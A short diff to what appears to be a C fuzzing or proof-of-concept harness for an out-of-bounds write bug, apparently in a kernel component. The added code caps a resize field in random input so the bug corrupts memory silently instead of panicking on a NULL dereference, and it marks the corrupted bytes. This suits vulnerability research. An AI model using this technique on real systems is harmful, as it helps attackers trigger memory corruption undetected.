@@ -166,6 +166,16 @@ int main(int argc, char **argv) {
         /* Fully random — this is what triggers the OOB */
         arc4random_buf(input, sizeof(input));
 
+        /* With PGZ disabled (-no_pgz boot-arg), OOB writes are silent.
+         * Only NULL deref (huge resize → failed alloc) still panics.
+         * Cap resize to avoid NULL but allow OOB:
+         * If the random value at 0x7C is > 0x10000, mask it down.
+         * This still allows large-enough values to trigger OOB
+         * while preventing the billion-element allocation that NULLs. */
+        uint32_t resize = *(uint32_t *)(input + 0x7C);
+        if (resize > 0x10000)
+            *(uint32_t *)(input + 0x7C) = resize & 0xFFFF;
+
         /* Stamp last 512 bytes with identifiable pattern */
         for (int j = 4096 - 512; j < 4096 - 7; j += 8) {
             memcpy(input + j, "CORRUPT!", 8);
